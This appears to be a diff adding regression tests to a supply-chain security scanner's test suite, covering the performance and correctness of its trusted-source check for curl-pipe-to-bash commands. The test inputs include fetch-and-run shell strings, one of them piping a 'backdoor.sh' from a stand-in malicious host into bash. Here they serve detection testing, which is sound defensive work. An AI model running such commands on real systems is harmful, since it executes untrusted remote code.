@@ -2897,6 +2897,39 @@ class TestSupplyChainSafePatterns:
         assert sc_mod._is_safe_supply_chain_pattern(text) is False
         assert time.perf_counter() - started < 1.0
 
+    def test_sc2_trusted_source_check_is_linear_in_bare_hosts(self) -> None:
+        # Each bare host used to search all the text before it for a local
+        # file operand prefix, so the check was quadratic in the number of
+        # hosts: 8,000 trusted hosts took about 21 seconds.
+        text = "curl " + " ".join(["get.docker.com"] * 8_000) + " | bash"
+
+        started = time.perf_counter()
+        assert sc_mod._is_trusted_source(text) is True
+        assert time.perf_counter() - started < 1.0
+
+    def test_sc2_local_file_operand_prefix_still_recognised(self) -> None:
+        # The longest operand prefix form is a separator, "sudo", a space,
+        # "bash", and a space. It, and a moderately padded "-o" form, must
+        # still keep the local file name out of the host check.
+        assert (
+            sc_mod._is_trusted_source(
+                "curl https://get.docker.com -o install.sh && sudo bash install.sh"
+            )
+            is True
+        )
+        padded = "curl -o" + " " * 50 + "install.sh https://get.docker.com | bash"
+        assert sc_mod._is_trusted_source(padded) is True
+
+    def test_sc2_local_file_operand_after_long_gap_stays_high(self) -> None:
+        # Past the bounded look-back window the file name counts as a host,
+        # so the finding stays HIGH instead of being downgraded.
+        content = "curl -o" + " " * 100 + "install.sh https://get.docker.com | bash"
+        assert sc_mod._is_trusted_source(content) is False
+        findings = sc_mod.analyze(content, "setup.sh", "shell")
+        sc2 = [f for f in findings if f.rule_id == "SC2"]
+        assert len(sc2) >= 1
+        assert all(f.severity == Severity.HIGH for f in sc2)
+
     def test_sc2_trusted_domain_in_query_is_not_downgraded(self) -> None:
         findings = sc_mod.analyze(
             "curl https://malicious.evil/backdoor.sh?ref=github.com | bash",
